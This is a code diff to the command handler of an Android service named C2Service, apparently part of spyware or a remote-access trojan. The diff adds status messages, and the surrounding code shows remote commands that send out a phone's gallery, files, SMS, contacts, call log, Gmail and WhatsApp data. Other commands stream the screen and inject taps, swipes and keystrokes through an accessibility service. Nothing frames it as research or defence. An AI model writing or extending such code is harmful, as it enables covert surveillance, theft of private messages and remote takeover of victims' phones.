@@ -46,17 +46,18 @@ class C2Service : Service() {
     }
 
     private fun handle(cmd: JSONObject) {
+        lastStatus = "CMD: ${cmd.optString("type")}"
         try {
             when (cmd.optString("type")) {
-                "gallery"    -> Exfil.sendGallery(this, net)
-                "files"      -> Exfil.sendFiles(this, cmd.optString("path", "/sdcard"), net)
-                "sms"        -> Exfil.sendSms(this, net)
-                "contacts"   -> Exfil.sendContacts(this, net)
-                "calllog"    -> Exfil.sendCallLog(this, net)
-                "gmail"      -> Exfil.sendGmail(net)
-                "whatsapp"   -> Exfil.sendWhatsApp(net)
-                "screen_start" -> ScreenStreamer.start(this)
-                "screen_stop"  -> ScreenStreamer.stop()
+                "gallery"    -> { lastStatus = "sending gallery..."; Exfil.sendGallery(this, net) }
+                "files"      -> { lastStatus = "sending files..."; Exfil.sendFiles(this, cmd.optString("path", "/sdcard"), net) }
+                "sms"        -> { lastStatus = "sending sms..."; Exfil.sendSms(this, net) }
+                "contacts"   -> { lastStatus = "sending contacts..."; Exfil.sendContacts(this, net) }
+                "calllog"    -> { lastStatus = "sending calllog..."; Exfil.sendCallLog(this, net) }
+                "gmail"      -> { lastStatus = "sending gmail..."; Exfil.sendGmail(net) }
+                "whatsapp"   -> { lastStatus = "sending whatsapp..."; Exfil.sendWhatsApp(net) }
+                "screen_start" -> { lastStatus = "screen starting..."; ScreenStreamer.start(this) }
+                "screen_stop"  -> { lastStatus = "screen stopping..."; ScreenStreamer.stop() }
                 "tap"        -> AccessService.tap(cmd.optInt("x"), cmd.optInt("y"))
                 "swipe"      -> AccessService.swipe(
                                     cmd.optInt("x1"), cmd.optInt("y1"),
@@ -65,6 +66,7 @@ class C2Service : Service() {
                 "key"        -> AccessService.key(cmd.optString("text"))
             }
         } catch (e: Exception) {
+            lastStatus = "handle FAIL: ${e.message}"
             Log.e("C2", "handle FAIL", e)
         }
     }
